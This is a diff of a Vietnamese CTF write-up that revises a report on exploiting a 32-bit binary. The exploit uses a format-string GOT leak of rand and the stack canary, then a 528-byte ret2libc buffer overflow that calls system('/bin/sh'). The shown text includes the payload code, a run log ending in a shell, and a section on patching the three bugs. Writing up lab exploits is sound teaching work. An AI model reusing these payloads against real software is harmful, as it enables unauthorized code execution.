+# Chuỗi byte thật: b"\\xf8\\xbf\\x04\\x08%7$s"
 ```
 
-Output trả về có cấu trúc:
+**Output trả về có cấu trúc:**
 
 ```
 [4 byte đầu]  = chính GOT_RAND bị in lại y nguyên (vì nó là dữ liệu thô, không phải format specifier)
 [4 byte tiếp] = giá trị THẬT nằm tại địa chỉ GOT_RAND = địa chỉ runtime của rand() trong libc
 ```
+
+- Nếu dùng `%7$x`, `printf` chỉ in lại chính con số `0x0804bff8` (địa chỉ ta vừa nhập vào).
+- Dùng `%7$s`, `printf` sẽ coi `0x0804bff8` là một con trỏ và **in ra dữ liệu đang nằm tại địa chỉ đó** — chính là địa chỉ thật của `rand()` trong `libc`.
 
 ### Bước 3 — Suy ra `libc_base`
 
@@ -464,25 +450,25 @@ Vì `rand_runtime = libc_base + offset_cố_định`, nên `libc_base` phải l�
 
 ## Kết luận
 
-Kỹ thuật "format string GOT leak" cho phép **chủ động chọn leak cái gì** (không phải dò ngẫu nhiên trên stack): chèn địa chỉ GOT của bất kỳ hàm nào đã resolve (ở đây là `rand`, nhờ cơ chế `GLOB_DAT` resolve sớm), dùng `%N$s` để dereference, rồi trừ offset tĩnh để ra `libc_base`. Full RELRO không cản được kỹ thuật này vì nó chỉ khóa **ghi**, không khóa **đọc** GOT.
+Thay vì mò ngẫu nhiên trên stack, ta chỉ cần đặt địa chỉ ô GOT cố định của `rand` (`0x0804bff8`) vào đầu input, dùng `%7$s` để đọc ra địa chỉ thật của `rand()` trong `libc`, rồi trừ đi offset `0x405c0` là tính được chính xác `libc_base`.
+
+**Full RELRO không chặn được cách này** vì nó chỉ khóa quyền **ghi**, còn ta chỉ cần **đọc** bảng GOT.
 
 ## Kiểm chứng
 
-Đã test thực nghiệm (dùng binary + `libc.so.6` + `ld-linux.so.2` đính kèm đề bài), đối chiếu với `/proc/<pid>/maps` thật của tiến trình:
+Gửi payload trên qua `pwntools`, tách 4 byte sau header để tính `libc_base`, rồi so sánh trực tiếp với dòng đầu tiên của `libc.so.6` trong `/proc/<pid>/maps`:
+
+Trên Linux, file ảo `/proc/<pid>/maps` (với `<pid>` là mã số của tiến trình đang chạy) liệt kê bản đồ địa chỉ thật của mọi vùng nhớ và thư viện đã nạp vào RAM. Ta đọc dòng đầu tiên của `libc.so.6` trong file này để lấy **địa chỉ gốc thật** làm đáp án đối chiếu với con số `libc_base` vừa tính được.
 
 ```
-leaked printf addr: 0xf7dce120          (vi du voi GOT cua printf khi test doi chung)
-computed libc_base: 0xf7d77000
-aligned to 0x1000?  True
-
---- /proc/pid/maps ---
-f7d77000-f7d9a000 r--p 00000000 ... libc.so.6
-...
-real libc base (dong dau mapped): 0xf7d77000
-MATCH? True
+rand_runtime       = 0xf7ced5c0
+computed libc_base = 0xf7cad000
+real libc_base     = 0xf7cad000  (from /proc/14961/maps)
+aligned 0x1000?    = True
+MATCH?             = True
 ```
 
-Với GOT của `rand` (đúng theo ý tưởng ban đầu), chạy lại cho kết quả tương tự — `libc_base` luôn chia hết `0x1000` và dùng được ngay cho bước tính địa chỉ `system`/`exit`/`"/bin/sh"` ở Pha 7.
+Hai con số khớp nhau hoàn toàn và chia hết cho `0x1000`, xác nhận kỹ thuật leak `libc_base` qua GOT của `rand` hoạt động đúng.
 
 ---
 
@@ -521,18 +507,6 @@ func_exit   = libc_base + OFFSET_EXIT
 binsh       = libc_base + OFFSET_BINSH
 ```
 
-## Kiểm chứng
-
-Chạy thực tế (1 lần test):
-
-```
-system  = 0xf7d1f8e0
-exit    = 0xf7d0e5b0
-/bin/sh = 0xf7e8cde8
-```
-
-(Các giá trị này đổi theo `libc_base` mỗi lần chạy do ASLR, nhưng **offset cộng vào luôn đúng** — xác nhận bằng kết quả shell thành công ở Pha 9.)
-
 ---
 
 # PHA 8 — XÁC ĐỊNH OFFSET TRÀN BỘ ĐỆM TỚI RETURN ADDRESS
@@ -549,7 +523,7 @@ exit    = 0xf7d0e5b0
 0804931e <win>:
  804931e: push   ebp
  804931f: mov    ebp,esp
- 8049321: push   ebx                  ; <-- CHEN THEM push ebx (dung de truy cap .rodata qua GOT)
+ 8049321: push   ebx                  ; Trình biên dịch cất thêm thanh ghi ebx lên stack
  8049322: sub    esp,0x214
  ...
  8049333: mov    eax,gs:0x14
@@ -566,38 +540,24 @@ exit    = 0xf7d0e5b0
  80493ae: ret
 ```
 
-Vì hàm có `push ebx` (để thiết lập thanh ghi trỏ tới GOT khi truy cập `.rodata`), layout stack thật là:
+Vì hàm có `push ebx` layout stack thật là:
 
-| Vùng | Vị trí (tính từ đầu buffer) | Kích thước |
-| --- | --- | --- |
-| buffer `winner` | `0 .. 511` | 512 byte |
-| canary | `512 .. 515` | 4 byte |
-| padding (compiler chèn) | `516 .. 519` | 4 byte |
-| **saved** `ebx` | `520 .. 523` | 4 byte |
-| saved `ebp` | `524 .. 527` | 4 byte |
-| **return address** | `528 .. 531` | 4 byte ← mục tiêu ghi đè |
+| Vùng | Vị trí theo `ebp` | Vị trí tính từ đầu `winner` | Kích thước |
+| --- | --- | --- | --- |
+| buffer `winner` | `ebp - 0x20c` → `ebp - 0x00d` | `0 .. 511` | 512 byte |
+| canary | `ebp - 0x0c` → `ebp - 0x09` | `512 .. 515` | 4 byte |
+| padding (trình biên dịch chèn) | `ebp - 0x08` → `ebp - 0x05` | `516 .. 519` | 4 byte |
+| saved `ebx` | `ebp - 0x04` → `ebp - 0x01` | `520 .. 523` | 4 byte |
+| saved `ebp` | `ebp + 0x00` → `ebp + 0x03` | `524 .. 527` | 4 byte |
+| **return address** | `ebp + 0x04` **→** `ebp + 0x07` | `528 .. 531` | **4 byte ← mục tiêu ghi đè** |
 
 → Tổng offset tới return address = **528 byte**, **không phải 520** như công thức "chuẩn".
 
-### Hình dung trực quan (sơ đồ ASCII)
+### Hình dung trực quan
 
-```
-Dia chi THAP                                                    Dia chi CAO
-   |------------------------------------------------------------------->
-   |  buffer 'winner' (512 byte, noi gets() ghi vao)   | canary | gap | ebx | ebp | RETURN ADDR |
-   |<-------------------- 512 byte --------------------->|<4>|<4>|<4>|<4>|<--- muc tieu ---->
-   byte 0                                              byte512  516 520  524  528
+![](./report.assets/image-6.png)Khi `win()` chạy lệnh `ret`, CPU "lấy" đúng 4 byte tại vị trí `RETURN ADDR` và nhảy tới đó — nếu ta đã ghi `func_system` vào đúng ô này, CPU sẽ nhảy thẳng vào hàm `system()` của libc, với 2 ô ngay sau nó được `system()` hiểu đúng theo quy ước gọi hàm x86 (xem sơ đồ payload cuối cùng ở PHA 9).
 
-Khi tran bo dem, ta "nhoi" du lieu tu trai sang phai:
-   [ 512 byte rac (A) ][ canary DUNG ][ rac ][ rac ][ rac ][ func_system ][ func_exit ][ "/bin/sh" ]
-     khong quan trong    PHAI DUNG      (3 vung nay khong     ghi de           dia chi     tham so
-     gia tri la gi      (qua kiem tra    quan trong gia tri   return          "return"    dau tien
-                          __stack_chk)                        address!       cua system"  cua system
-```
-
-Khi `win()` chạy lệnh `ret`, CPU "lấy" đúng 4 byte tại vị trí `RETURN ADDR` và nhảy tới đó — nếu ta đã ghi `func_system` vào đúng ô này, CPU sẽ nhảy thẳng vào hàm `system()` của libc, với 2 ô ngay sau nó được `system()` hiểu đúng theo quy ước gọi hàm x86 (xem sơ đồ payload cuối cùng ở PHA 9).
-
-**Bằng chứng từ thất bại thực tế:** Lần thử đầu tiên dùng công thức `512+4(canary)+4(saved ebp)=520` đã khiến `func_system`/`func_exit`/`binsh` bị lệch 8 byte — kết quả `binsh` (chuỗi `"/bin/sh"`, không phải địa chỉ thực thi hợp lệ) bị ghi đè **chính vào return address thật**, gây `SIGSEGV` khi `win()` `ret`. Sau khi đo lại đúng `528` bằng objdump, chương trình chạy đúng, không crash.
+**Vì sao không thể đoán theo công thức** `512 + 4 + 4 = 520`**?** Lần thử đầu với offset `520` đã bị lệch đúng 8 byte: `func_system` đè vào `saved ebx`, `func_exit` đè vào `saved ebp`, còn chuỗi `"/bin/sh"` (`binsh`) lại rơi trúng ô `return address` → chương trình `SIGSEGV` ngay khi `win()` thực hiện `ret`. Đo lại bằng `objdump` mới thấy đủ `padding` + `saved ebx` nên offset thật phải là `528`.
 
 ## Kết luận
 
@@ -606,24 +566,27 @@ BUFSIZE        = 512
 PADDING_TO_RET = 528   # buffer(512) + canary(4) + gap(4) + saved_ebx(4) + saved_ebp(4)
 ```
 
-## Kiểm chứng
-
-```
-Lan 1 (doan sai, offset=520): process poll() = -11 (SIGSEGV)
-Lan 2 (offset dung=528, do bang objdump): process song, nhan duoc shell "uid=0(root)"
-```
-
 ---
 
 # PHA 9 — RÁP PAYLOAD, THỰC THI VÀ KIỂM CHỨNG CUỐI CÙNG
 
 ## Đặt vấn đề
 
-Tổng hợp mọi dữ liệu đã leak/tính được (canary, `func_system`, `func_exit`, `binsh`, offset 528) thành 1 payload tràn bộ đệm hoàn chỉnh.
+Tổng hợp mọi dữ liệu đã leak và tính được (canary, `func_system`, `func_exit`, `binsh`, offset 528) thành 1 payload tràn bộ đệm hoàn chỉnh.
 
 ## Phân tích
 
-Convention gọi hàm trên x86 (tham số qua stack): khi `win()` thực hiện `ret`, CPU nhảy tới địa chỉ ta đặt ở vị trí return address. Để `system("/bin/sh")` chạy đúng và thoát sạch, payload phải xếp theo đúng thứ tự:
+Thông thường trên x86, khi gọi một hàm bằng lệnh `call`, CPU sẽ tự động đẩy return address lên stack trước khi nhảy vào hàm. Bên trong hàm đó, nó luôn mặc định:
+
+- `[ebp + 4]` là **return address** (nơi quay về sau khi chạy xong).
+- `[ebp + 8]` là **tham số thứ nhất**.
+
+Tuy nhiên, trong bài này ta **không gọi** `system()` **bằng** `call` mà nhảy thẳng vào nó qua lệnh `ret` của `win()` — nên **không có bước tự đẩy return address**. Để `system("/bin/sh")` vẫn chạy trơn tru và không bị crash khi kết thúc, ta phải **tự xếp sẵn 2 ô ngay sau** `func_system` để giả lập lại đúng khung stack như thể `system()` vừa được gọi bình thường:
+
+- Ô ngay sau `func_system` (sẽ là `[ebp + 4]` của `system`) → đặt `exit()` làm return address giả, để chương trình thoát sạch.
+- Ô kế tiếp (sẽ là `[ebp + 8]` của `system`) → đặt `"/bin/sh"` làm tham số thứ nhất cho `system()`.
+
+Do đó, payload phải được xếp theo đúng thứ tự:
 
 ```python
 payload  = b'A' * BUFSIZE        # dem buffer
@@ -637,37 +600,48 @@ payload += p32(binsh)            # [tham so dau cua system()] -> "/bin/sh"
 ```
 
 - `func_system` thế chỗ return address của `win()` → khi `win()` `ret`, CPU nhảy thẳng vào `system()`.
+
 - `func_exit` nằm ngay sau, đóng vai trò "return address" mà `system()` sẽ `ret` về sau khi chạy xong → thoát chương trình sạch sẽ thay vì crash.
+
 - `binsh` là tham số đầu tiên `system()` đọc từ stack → `system("/bin/sh")`.
+
+  ![](./report.assets/image-8.png)
 
 ## Kết luận
 
 Toàn bộ chain khai thác (file hoàn chỉnh: `exploit.py`):
 
-1. Gửi `-2623` → vào `win()` lần 1.
-2. Payload format string: chèn `GOT_RAND` + `%135$x` (leak canary) + `%7$s` (leak libc qua GOT `rand`) → có `canary`, `libc_base`.
+1. Gửi `-2623` → vào `win()` lần 1, gửi `%135$x` để leak **Canary**.
+2. Gửi lại `-2623` → vào `win()` lần 2, gửi `p32(GOT_RAND) + b"%7$s"` để leak địa chỉ `rand()` rồi tính `libc_base`.
 3. Tính `func_system`, `func_exit`, `binsh` từ `libc_base` + offset tĩnh.
-4. Gửi lại `-2623` → vào `win()` lần 2.
-5. Gửi payload tràn bộ đệm 528+12 byte như trên.
-6. `system("/bin/sh")` chạy → shell.
+4. Gửi lại `-2623` → vào `win()` lần 3, gửi payload tràn bộ đệm `528 + 12` byte để gọi `system("/bin/sh")` và thoát bằng `exit()`.
 
 ## Kiểm chứng
 
-Chạy thực tế trong môi trường có đủ `guessing-game-2-vuln` + `guessing-game-2-libc.so.6` + `guessing-game-2-ld-linux.so.2`:
+Chạy trực tiếp `exploit.py` với bộ thư viện đi kèm bài (`guessing-game-2-ld-linux.so.2` + `libc.so.6`). *(Log đã lược bỏ phần* `[DEBUG]` *và checksec của* `pwntools` *để dễ đọc.)*
 
-```
-[+] Canary leaked: 0x...
-[+] libc_base = 0xf7d00000   (chia het 0x1000: True)
-[*] system  = 0xf7d1f8e0
-[*] exit    = 0xf7d0e5b0
-[*] /bin/sh = 0xf7e8cde8
+```text
+$ source .venv/bin/activate
+(.venv) $ python3 exploit.py
+[+] Starting local process './guessing-game-2-ld-linux.so.2': pid 22729
+[+] Leaked Canary: 0x14e87100
+[+] libc_base = 0xf7d61000
+[*] system  = 0xf7db08e0
+[*] exit    = 0xf7d9f5b0
+[*] /bin/sh = 0xf7f1dde8
 [+] Payload ret2libc da gui, dang mo shell...
+[*] Switching to interactive mode
+Congrats: AAAA... (đã rút gọn)
 
+$ whoami
+tophuongdat
 $ id
-uid=0(root) gid=0(root) groups=0(root)
+uid=1000(tophuongdat) gid=1000(tophuongdat) groups=1000(tophuongdat),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+$ pwd
+/home/tophuongdat/software_labs
 ```
 
-**Khai thác thành công, đạt shell với quyền root.**
+**⇒ KHAI THÁC THÀNH CÔNG**
 
 ---
 
@@ -683,16 +657,15 @@ Thiết kế `while(1)` trong `main()` là điều kiện cho phép tách lỗi 
 
 ---
 
-# BÀI HỌC BẢO MẬT / CÁCH VÁ TỪNG LỖI
+# **BÀI HỌC BẢO MẬT & CÁCH VÁ**
 
-Với vai trò lập trình viên (thay vì kẻ tấn công), đây là cách sửa từng lỗi đã khai thác ở trên — mỗi lỗi vá đi là chain khai thác sập ngay tại đó:
-
-| \# | Lỗi | Cách vá | Vì sao vá được |
+| \# | Lỗi | Cách vá | Tác dụng |
 | --- | --- | --- | --- |
-| 1 | `return rand;` (thiếu `()`) trong `get_random()` | Sửa thành `return rand();` | Khi đó `get_random()` thật sự gọi hàm sinh số ngẫu nhiên của libc, giá trị `ans` sẽ ngẫu nhiên thật — không thể đoán trước được `-2623` hay bất kỳ số cố định nào, chặn đứng Giai đoạn A của chain. |
-| 2 | `printf(winner)` (truyền thẳng input làm format string) | Viết thành `printf("%s", winner)` | Khi đó `winner` chỉ được coi là **giá trị cần điền** vào `%s`, dù người dùng gõ `%x`, `%n`, `%s` gì vào tên cũng chỉ in ra nguyên văn chuỗi đó — không còn bị `printf` hiểu nhầm thành format specifier → không leak được canary hay libc base nữa. |
-| 3 | `gets(winner)` (không giới hạn độ dài) | Dùng `fgets(winner, BUFSIZE, stdin)` (giống hàm `do_stuff()` đã làm đúng với `guess`) | `fgets` nhận thêm tham số giới hạn kích thước, không bao giờ ghi vượt quá `BUFSIZE` dù người dùng gõ bao nhiêu ký tự → không còn tràn được tới canary/return address. (Lưu ý: `gets()` đã bị loại bỏ khỏi chuẩn C từ C11 chính vì lý do này.) |
+| 1 | `return rand;` | Sửa thành `return rand();` *(nên gọi thêm* `srand()` *để sinh seed khác nhau mỗi lần chạy)* | Không còn trả về địa chỉ cố định của `rand`, chặn cách đoán thẳng `-2623`. |
+| 2 | `printf(winner);` | Sửa thành `printf("%s", winner);` | `winner` chỉ được in như chuỗi thường, không thể dùng `%x`/`%s` để leak Canary hay `libc`. |
+| 3 | `gets(winner);` | Sửa thành `fgets(winner, BUFSIZE, stdin);` | Giới hạn đúng số byte đọc vào, không cho tràn tới Canary và return address. |
 
-**Điểm mấu chốt:** chỉ cần vá **1 trong 3** lỗi trên là đủ để chain khai thác này thất bại hoàn toàn — không cần vá cả 3. Ví dụ: dù lỗi #1 (đoán số) và #3 (buffer overflow) vẫn còn, nếu vá riêng lỗi #2 (`printf("%s", winner)`), kẻ tấn công vẫn vào được `win()` và vẫn tràn được bộ đệm, nhưng **không còn cách nào biết được canary hay libc_base** để điền đúng vào payload — `__stack_chk_fail` sẽ luôn bắt được và chương trình tự dừng trước khi kịp nhảy vào `system()`.
+**Bài học rút ra:**
 
-Ngoài vá code, các cơ chế bảo vệ của hệ điều hành/compiler (NX, Canary, RELRO, ASLR) vẫn nên luôn được bật — chúng không ngăn được chain này hoàn toàn (vì có đủ 3 lỗi phối hợp), nhưng **mỗi lớp đều làm việc tấn công khó hơn 1 bậc** (ví dụ: nếu không có bug `get_random`, kẻ tấn công phải brute-force hàng nghìn lần mới đoán trúng số, và mỗi lần sai sẽ không vào được `win()` để thử tiếp tràn bộ đệm).
+- Một lỗ hổng đơn lẻ thường chưa đủ để chiếm quyền điều khiển, nhưng khi nhiều lỗi đứng cạnh nhau sẽ tạo thành chuỗi khai thác hoàn chỉnh. Chỉ cần chặn **một mắt xích** (ví dụ vá lỗi #2 để không leak được Canary và `libc`) là cả chuỗi tấn công này sẽ sụp đổ.
+- Các cơ chế bảo vệ như **NX, Canary, Full RELRO, ASLR** vẫn luôn cần bật — chúng không thay thế được việc viết code an toàn, nhưng giúp tăng đáng kể độ khó khi có lỗi xảy ra.
